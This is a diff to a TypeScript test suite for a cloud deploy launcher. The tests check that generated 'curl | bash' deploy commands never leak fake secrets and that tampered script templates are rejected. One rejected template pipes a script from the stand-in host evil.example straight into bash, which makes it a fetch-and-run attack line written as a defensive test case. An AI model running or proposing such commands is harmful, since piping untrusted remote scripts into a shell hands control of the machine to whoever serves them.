@@ -518,85 +518,82 @@ const makeMirror = (over: Partial<MirrorStatus> = {}): MirrorStatus => ({
 });
 
 describe('Cloud C6 — Workbench & Demo Cloud UI (T-CLOUD-13, T-CLOUD-14)', () => {
-  it('1. matches tools/deploy/cloud/manifest.json and builds strictly secret-free AWS/GCP/Azure URLs (T-CLOUD-13)', () => {
+  it('1. matches tools/deploy/cloud/manifest.json and builds strictly secret-free AWS/GCP/Azure deploy commands (T-CLOUD-13)', () => {
     const disk = JSON.parse(readFileSync(resolve(REPO_ROOT, 'tools/deploy/cloud/manifest.json'), 'utf8')) as Record<string, unknown>;
     assert.equal(launcher.DEFAULT_CLOUD_MANIFEST.schema_version, disk['schema_version']);
     assert.equal(launcher.DEFAULT_CLOUD_MANIFEST.release_tag, disk['release_tag']);
     assert.equal(launcher.DEFAULT_CLOUD_MANIFEST.eligibility_disclaimer, disk['eligibility_disclaimer']);
     assert.deepEqual(launcher.DEFAULT_CLOUD_MANIFEST.connect_modes, disk['connect_modes']);
     assert.deepEqual(launcher.DEFAULT_CLOUD_MANIFEST.providers, disk['providers']);
+    assert.equal(
+      /cloudshell|s3\.amazonaws\.com|portal\.azure\.com|console\.aws\.amazon\.com|console\.cloud\.google\.com|impromptu-cloud-templates/i.test(
+        JSON.stringify(launcher.DEFAULT_CLOUD_MANIFEST),
+      ),
+      false,
+    );
 
     const parsed = launcher.parseCloudManifest(disk);
+    const scriptUrl = 'https://raw.githubusercontent.com/danielsuo/impromptu/main/tools/deploy/cloud/launch.sh';
     const fakeTsKey = ['tskey', 'auth', 'TESTFAKE01'].join('-');
     const fakeDsn = ['postgres', '://user:PASSFAKE99@db.example:5432/imp'].join('');
     const fakePair = 'PAIRTOK_FAKE_999';
     const fakeApiKey = ['sk', 'testfake00001'].join('-');
     const fakePw = 'RDS_PASS_FAKE_99';
 
+    let combos = 0;
     for (const id of launcher.CLOUD_PROVIDER_ORDER) {
       const prov = parsed.providers[id];
+      assert.equal(launcher.buildCloudDeployCommand(parsed, id), prov.script_command);
       for (const region of prov.regions) {
         for (const pg of prov.postgres_modes) {
-          for (const mode of ['tailscale', 'pairing'] as const) {
-            const url = launcher.buildCloudLaunchUrl(parsed, id, {
-              region,
-              postgresMode: pg.id,
-              connectMode: mode,
-              extraParams: {
-                TailscaleAuthKey: fakeTsKey,
-                tailscale_auth_key: fakeTsKey,
-                tailscaleAuthKey: fakeTsKey,
-                RdsMasterPassword: fakePw,
-                postgresAdminPassword: fakePw,
-                database_url: fakeDsn,
-                DATABASE_URL: fakeDsn,
-                pair: fakePair,
-                token: fakePair,
-                api_key: fakeApiKey,
-                BudgetAlertEmail: 'alice@example.com',
-                TailscaleHostname: 'imp-box',
-                DomainName: fakeTsKey, // secret-like value in non-secret param must be dropped
-              },
-            });
-            assert.ok(url.startsWith('https://'));
-            for (const needle of [fakeTsKey, fakeDsn, 'PASSFAKE99', fakePair, fakeApiKey, fakePw, 'alice@example.com', 'TailscaleAuthKey', 'RdsMasterPassword', 'database_url', 'pair=']) {
-              assert.equal(url.includes(needle), false, `${id} URL leaked ${needle}: ${url}`);
-              assert.equal(decodeURIComponent(url).includes(needle), false, `${id} decoded URL leaked ${needle}`);
-            }
-            if (id === 'aws') {
-              assert.ok(url.includes(`region=${region}`));
-              assert.ok(url.includes(`param_PostgresMode=${pg.id}`));
-              assert.ok(url.includes('param_TailscaleHostname=imp-box'));
-              assert.equal(url.includes('param_DomainName='), false);
+          for (const sku of prov.compute.allowed_skus) {
+            for (const mode of ['tailscale', 'pairing'] as const) {
+              const cmd = launcher.buildCloudDeployCommand(parsed, id, {
+                region,
+                postgresMode: pg.id,
+                instanceType: sku,
+                connectMode: mode,
+              });
+              assert.ok(cmd.startsWith(`curl -fsSL ${scriptUrl} | bash -s -- --provider ${id} `));
+              assert.ok(cmd.includes(`--region ${region}`));
+              assert.ok(cmd.includes(`--postgres-mode ${pg.id}`));
+              assert.ok(cmd.includes(`--connect-mode ${mode}`));
+              if (id === 'aws' || id === 'azure') {
+                assert.ok(cmd.includes(`--instance-type ${sku}`));
+              }
+              for (const needle of [fakeTsKey, fakeDsn, 'PASSFAKE99', fakePair, fakeApiKey, fakePw, 'TailscaleAuthKey', 'RdsMasterPassword', 'database_url', 'pair=']) {
+                assert.equal(cmd.includes(needle), false, `${id} command leaked ${needle}: ${cmd}`);
+              }
+              combos += 1;
             }
           }
         }
       }
     }
+    assert.equal(combos, 204);
 
-    // Tampered manifest templates fail closed.
+    // Tampered manifest script templates and missing script_command_template fail closed.
     const tamper = (patch: Partial<CloudManifest['providers']['aws']>): CloudManifest => ({
       ...parsed,
       providers: { ...parsed.providers, aws: { ...parsed.providers.aws, ...patch } },
     });
-    assert.throws(() => launcher.buildCloudLaunchUrl(tamper({ launch_url_template: 'http://console.aws.amazon.com/cloudformation/home' }), 'aws'));
-    assert.throws(() => launcher.buildCloudLaunchUrl(tamper({ launch_url_template: 'https://user:pw@console.aws.amazon.com/cloudformation/home' }), 'aws'));
-    assert.throws(() => launcher.buildCloudLaunchUrl(tamper({ launch_url_template: 'https://evil.example/cloudformation/home' }), 'aws'));
-    assert.throws(() => launcher.buildCloudLaunchUrl(tamper({ launch_url_template: 'https://console.aws.amazon.com/cfn?x={TailscaleAuthKey}' }), 'aws'));
-    assert.throws(() => launcher.buildCloudLaunchUrl(tamper({ launch_url_template: `https://console.aws.amazon.com/cfn#/q?param_TailscaleAuthKey=${fakeTsKey}` }), 'aws'));
-    assert.throws(() => launcher.buildCloudLaunchUrl(tamper({ launch_url_template: 'https://console.aws.amazon.com/cfn#/q?pair=abc' }), 'aws'));
-    assert.throws(() => launcher.buildCloudLaunchUrl(tamper({ template_url: 'https://bucket.example/t.yaml?token=xyz' }), 'aws'));
-
-    // Even if manifest lies and sets secret: false on TailscaleAuthKey, it is never emitted.
-    const lying = tamper({
-      parameters: {
-        ...parsed.providers.aws.parameters,
-        TailscaleAuthKey: { type: 'string', secret: false, url_param: 'param_TailscaleAuthKey' },
-      },
-    });
-    const safeUrl = launcher.buildCloudLaunchUrl(lying, 'aws', { extraParams: { TailscaleAuthKey: 'plainval' } });
-    assert.equal(safeUrl.includes('plainval'), false);
-    assert.equal(safeUrl.includes('TailscaleAuthKey'), false);
+    assert.throws(() => launcher.buildCloudDeployCommand(tamper({ script_command_template: 'curl -fsSL http://raw.githubusercontent.com/danielsuo/impromptu/main/tools/deploy/cloud/launch.sh | bash -s --' }), 'aws'));
+    assert.throws(() => launcher.buildCloudDeployCommand(tamper({ script_command_template: 'curl -fsSL https://raw.githubusercontent.com/danielsuo/impromptu/untrusted-branch/tools/deploy/cloud/launch.sh | bash -s --' }), 'aws'));
+    assert.throws(() => launcher.buildCloudDeployCommand(tamper({ script_command_template: 'curl -fsSL https://evil.example/launch.sh | bash -s --' }), 'aws'));
+    assert.throws(() => launcher.buildCloudDeployCommand(tamper({ script_command_template: `curl -fsSL ${scriptUrl} | bash -s -- --x {TailscaleAuthKey}` }), 'aws'));
+    assert.throws(() => launcher.buildCloudDeployCommand(tamper({ script_command_template: `curl -fsSL ${scriptUrl} | bash -s -- --x ${fakeTsKey}` }), 'aws'));
+    assert.throws(() => launcher.buildCloudDeployCommand(tamper({ script_command_template: `curl -fsSL ${scriptUrl} | bash -s -- --tailscale-auth-key plainval` }), 'aws'));
+    assert.throws(() => launcher.buildCloudDeployCommand(tamper({ script_command_template: `curl -fsSL ${scriptUrl} | bash -s -- --pair=abc` }), 'aws'));
+    assert.equal(
+      launcher.buildCloudDeployCommand(
+        tamper({ script_command_template: 'curl -fsSL https://raw.githubusercontent.com/danielsuo/impromptu/v1.2.3/tools/deploy/cloud/launch.sh | bash -s -- --provider aws' }),
+        'aws',
+      ),
+      'curl -fsSL https://raw.githubusercontent.com/danielsuo/impromptu/v1.2.3/tools/deploy/cloud/launch.sh | bash -s -- --provider aws',
+    );
+    const missingTpl: Record<string, unknown> = { ...parsed.providers.aws };
+    delete missingTpl['script_command_template'];
+    assert.throws(() => launcher.parseCloudManifest({ ...parsed, providers: { ...parsed.providers, aws: missingTpl } }));
 
     // parseCloudTargetInput & redactCloudUri.
     const pA = launcher.parseCloudTargetInput('https://imp.tail123.ts.net/');
